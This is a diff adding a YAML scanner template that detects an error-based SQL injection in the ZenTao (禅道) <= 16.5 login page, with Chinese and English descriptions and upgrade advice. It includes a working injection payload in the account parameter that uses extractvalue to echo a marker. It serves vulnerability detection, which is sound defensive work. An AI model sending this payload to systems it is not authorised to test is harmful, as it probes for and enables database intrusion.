@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0510
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /user-login.html
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: account=$inj&password=123456
+    AdditionalParams: $inj=admin%27+and+extractvalue(1%2Cconcat(0x7e%2C0x74737374657374313233))%23
+    Remark: account 参数拼接 extractvalue 报错标记（$var 承载，避免引擎误解析括号），验证登录接口是否拼接 SQL
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: (?i)(XPATH syntax error|tsstest123)
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 禅道 16.5 user-login SQL注入
+    Description: |-
+      禅道 <= 16.5 的路由层（router.class.php）把 account 参数直接拼进登录 SQL：
+      account=admin' and extractvalue(1,concat(0x7e,<hex>))# 触发 XPATH 报错并回显标记串。
+      （**报错判定**）：响应命中 XPATH syntax error 或标记串 tsstest123 即判定。
+      已知边界：自定义错误页会吞掉报错（漏报）；login 页面有验证码的部署可能拦住请求（漏报）；
+      报错探测不读取真实数据。
+    Solution: 升级禅道到 16.6 及以上；account 参数化查询；开启登录防爆破。
+    AffectedProducts: 禅道项目管理软件 <= 16.5
+  en:
+    Name: ZenTao 16.5 user-login SQL Injection
+    Description: |-
+      The routing layer (router.class.php) of ZenTao <= 16.5 concatenates the account parameter into
+      the login SQL: account=admin' and extractvalue(1,concat(0x7e,<hex>))# triggers an XPATH error echoing the
+      marker.
+      Judgment basis (**error judgment**): the response matching XPATH syntax error or the tsstest123 marker
+      confirms it.
+      Known limitations: custom error pages swallow the error (miss); deployments with login CAPTCHA may block
+      the request (miss); error probing reads no real data.
+    Solution: Upgrade ZenTao to 16.6 or later; parameterize account; enable brute-force protection.
+    AffectedProducts: ZenTao project management software <= 16.5
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
